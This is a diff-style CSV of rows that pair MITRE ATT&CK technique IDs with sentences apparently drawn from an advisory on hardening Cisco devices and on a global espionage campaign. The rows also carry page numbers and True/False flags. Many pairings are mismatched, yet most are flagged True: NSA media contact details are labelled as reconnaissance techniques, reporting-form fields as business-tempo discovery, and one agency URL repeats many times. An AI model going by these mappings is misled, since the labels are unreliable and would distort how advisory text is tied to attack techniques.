+T1573.001,Symmetric Cryptography,"Ensure all logs sent to a centralized logging server are transmitted via a secure, authenticated, and encrypted channel (such as IPsec, TLS, or SSH tunnels).",21,True,True
+T1090.001,Internal Proxy,Implementing robust logging  Ensure logging is enabled and forwarded to a centralized server.,21,True,True
+T1090.002,External Proxy,Implementing robust logging  Ensure logging is enabled and forwarded to a centralized server.,21,True,True
+T1600.001,Reduce Key Space,Protect local credentials on Cisco networking devices using Type 8 (PBKDF2-SHA-256) where supported.,22,True,True
+T1556.004,Network Device Authentication,Store credentials using strong cryptography.,22,True,True
+T1601.001,Patch System Image,Disable the Cisco Smart Install feature.,22,True,True
+T1048.003,Exfiltration Over Unencrypted Non-C2 Protocol,"Disable outbound connections from the VTYs (e.g., transport output none).",22,True,True
+T1686.002,Network Device Firewall,Ensure a final deny any any log line is added to all configured ACLs.,22,True,True
+T1557.003,DHCP Spoofing,Disable Guest Shell where not operationally required.,22,True,True
+T1563.001,SSH Hijacking,Audit for unexpected enablement of IOS XR host SSH (sshd_operns) on TCP/57722.,22,True,True
+T1059.013,Container CLI/API,"For IOS XE, run guestshell disable to stop the container.",23,True,True
+T1059.013,Container CLI/API,"For NX-OS, run guestshell disable to stop the container.",23,True,True
+T1059.013,Container CLI/API,Use guestshell destroy to uninstall it and return resources to the system.,23,True,True
+T1552.007,Container API,"For IOS XE, run guestshell disable to stop the container.",23,True,True
+T1552.007,Container API,"For NX-OS, run guestshell disable to stop the container.",23,True,True
+T1552.007,Container API,Use guestshell destroy to uninstall it and return resources to the system.,23,True,True
+T1543.005,Container Service,"Where supported, disable the IOx subsystem with no iox to prevent container hosting entirely.",23,True,True
+T1546.004,Unix Shell Configuration Modification,Restrict (re)enabling Guest Shell.,23,True,True
+T1601.001,Patch System Image,"Perform periodic inventories and integrity checks of device storage (e.g., bootflash:) to detect unexpected files created from the container.",23,True,True
+T1601.002,Downgrade System Image,"Perform periodic inventories and integrity checks of device storage (e.g., bootflash:) to detect unexpected files created from the container.",23,True,True
+T1609,Container Administration Command,Use guestshell destroy to uninstall it and return resources to the system.,23,True,True
+T1610,Deploy Container,"Where supported, disable the IOx subsystem with no iox to prevent container hosting entirely.",23,True,True
+T1590.005,IP Addresses,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1590.002,DNS,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1590.003,Network Trust Dependencies,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1590.006,Network Security Appliances,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1592.001,Hardware,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1592.003,Firmware,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1593,Search Open Websites/Domains,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1595.001,Scanning IP Blocks,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1596.002,WHOIS,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1596.003,Digital Certificates,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1597.001,Threat Intel Vendors,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1599.001,Network Address Translation Traversal,Compromise of Networks Worldwide to Feed Global Espionage System,24,True,True
+T1590.001,Domain Properties,"Methods for initial access are a critical information gap for parties working to understand the scope, scale, and impact of these APT actors.",25,True,True
+T1590.002,DNS,Exfiltration infrastructure and associated techniques (Layer 2/Layer 3),25,True,True
+T1590.003,Network Trust Dependencies,Likely or confirmed compromised routing equipment connected to or used by government networks;,25,True,True
+T1590.005,IP Addresses,Exfiltration infrastructure and associated techniques (Layer 2/Layer 3),25,True,True
+T1591.001,Determine Physical Locations,"Date, time, and location of the incident;",25,True,True
+T1591.002,Business Relationships,Name of the submitting company or organization;,25,True,True
+T1591.003,Identify Business Tempo,Number of people affected;,25,True,True
+T1591.004,Identify Roles,Designated point of contact;,25,True,False
+T1592.002,Software,Type of activity and types of equipment affected by or used in the activity;,25,True,True
+T1593.001,Social Media,"Media Inquiries / Press Desk: NSA Media Relations: 443-634-0721, MediaRelations@nsa.gov",25,True,True
+T1594,Search Victim-Owned Websites,"Media Inquiries / Press Desk: NSA Media Relations: 443-634-0721, MediaRelations@nsa.gov",25,True,True
+T1595.001,Scanning IP Blocks,Exfiltration infrastructure and associated techniques (Layer 2/Layer 3),25,True,True
+T1593,Search Open Websites/Domains,https://report.ncsc.gov.uk/,26,True,True
+T1593,Search Open Websites/Domains,https://www.ofcom.org.uk,26,True,True
+T1593,Search Open Websites/Domains,https://supo.fi/en/contact,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aise,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi,26,True,True
+T1593,Search Open Websites/Domains,https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi,26,True,True
